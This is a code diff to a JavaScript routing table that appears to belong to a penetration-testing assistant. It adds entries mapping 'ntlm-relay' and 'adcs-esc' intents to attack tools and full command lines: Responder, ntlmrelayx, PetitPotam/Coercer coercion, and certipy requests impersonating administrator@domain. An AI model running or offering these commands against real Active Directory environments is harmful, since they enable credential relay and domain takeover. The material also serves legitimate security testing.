@@ -312,6 +312,18 @@ const ROUTES = [
     payloads: ["cors"],
   },
   {
+    intent: "ntlm-relay",
+    keys: ["ntlm relay", "ntlmrelayx", "responder", "smb relay", "coerce"],
+    tools: ["Responder", "ntlmrelayx", "PetitPotam", "Coercer"],
+    cmd: "responder -I eth0 -rdwv ; ntlmrelayx.py -tf targets.txt -smb2support -socks ; PetitPotam.py / Coercer coerce → relay SMB/LDAP/ADCS HTTP; kiểm signing/EPA trước khi relay",
+  },
+  {
+    intent: "adcs-esc",
+    keys: ["adcs", "esc1", "esc8", "certipy", "certificate template"],
+    tools: ["certipy", "ntlmrelayx", "Certify"],
+    cmd: "certipy find -u user@domain -p pass -dc-ip {target} -vulnerable -stdout ; certipy req -u user@domain -p pass -ca <CA> -template <Template> -upn administrator@domain -dc-ip {target} ; ESC8: ntlmrelayx.py -t http://{target}/certsrv/ -smb2support",
+  },
+  {
     intent: "csrf",
     keys: ["csrf", "csrf token", "xsrf", "cross-site request forgery", "anti-csrf"],
     tools: ["Burp", "browser devtools", "curl"],
